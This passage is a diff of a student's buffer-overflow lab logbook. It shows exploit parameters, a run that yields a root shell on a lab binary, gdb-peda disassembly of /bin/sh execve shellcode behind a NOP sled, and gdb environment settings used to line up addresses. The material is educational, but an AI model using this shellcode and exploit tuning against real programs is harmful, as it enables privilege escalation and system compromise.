@@ -192,38 +192,64 @@ Atempt 1:
 ![Exploit solved](./docs/images/logbook5/exploit_solved.jpg)
 
 
-Notice that with
 
-```py
-start = 400
-ret = 0xffffcb58 + 103
-offset = 132 + 4
+```c
+gdb-peda$ x/18i 0xffffcb58 + 265
+   0xffffcc61:	nop
+   0xffffcc62:	nop
+   0xffffcc63:	nop
+   0xffffcc64:	xor    eax,eax
+   0xffffcc66:	push   eax
+   0xffffcc67:	push   0x68732f2f
+   0xffffcc6c:	push   0x6e69622f
+   0xffffcc71:	mov    ebx,esp
+   0xffffcc73:	push   eax
+   0xffffcc74:	push   ebx
+   0xffffcc75:	mov    ecx,esp
+   0xffffcc77:	xor    edx,edx
+   0xffffcc79:	xor    eax,eax
+   0xffffcc7b:	mov    al,0xb
+   0xffffcc7d:	int    0x80
+   0xffffcc7f:	nop
+   0xffffcc80:	nop
+   0xffffcc81:	nop
+
 ```
+
+to get real addresses and not smaller address due to gdb env variables w ecan:
 
 ```sh
-[10/23/25]seed@VM:~/.../code$ ./exploit.py
-[10/23/25]seed@VM:~/.../code$ ./stack-L1
-Input size: 517
-Segmentation fault
+[10/24/25]seed@VM:~/.../code$ gdb /home/seed/labs/Lab5/code/stack-L1-dbg
 ```
 
-While with
-
-```py
-start = 400
-ret = 0xffffcb58 + 104
-offset = 132 + 4
+```c
+gdb-peda$ set env _=/home/seed/labs/Lab5/code/stack-L1-dbg
+gdb-peda$ unset env LINES
+gdb-peda$ unset env COLUMNS
 ```
 
-```sh
-[10/23/25]seed@VM:~/.../code$ ./exploit.py
-[10/23/25]seed@VM:~/.../code$ ./stack-L1
-Input size: 517
-# id
-uid=1000(seed) gid=1000(seed) euid=0(root) groups=1000(seed),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),120(lpadmin),131(lxd),132(sambashare),133(vboxsf),136(docker)
+we can then run the buffer overflow and check for addresses to try to locate shellcode:
 
+real addresses
+
+```c
+gdb-peda$ x/18i 0xffffcb58 + 265
+   0xffffcc71:	nop
+   0xffffcc72:	nop
+   0xffffcc73:	nop
+   0xffffcc74:	xor    eax,eax
+   0xffffcc76:	push   eax
+   0xffffcc77:	push   0x68732f2f
+   0xffffcc7c:	push   0x6e69622f
+   0xffffcc81:	mov    ebx,esp
+   0xffffcc83:	push   eax
+   0xffffcc84:	push   ebx
+   0xffffcc85:	mov    ecx,esp
+   0xffffcc87:	xor    edx,edx
+   0xffffcc89:	xor    eax,eax
+   0xffffcc8b:	mov    al,0xb
+   0xffffcc8d:	int    0x80
+   0xffffcc8f:	nop
+   0xffffcc90:	nop
+   0xffffcc91:	nop
 ```
-
-I think we can reasonably assume that the NOP sled adjacent to the shellcode starts at 0xffffcb58 + 104:
-
-The effective start of the useful NOP sled (the part that leads directly into the shellcode) is at 0xffffcb58 + 104, where 0xffffcb58 was the value given by %ebp in gdb. according to those gdb address that nop sled would be at 0xffffcb58 + 8, maybe meaning that the real ebp = gdb_ebp + 96
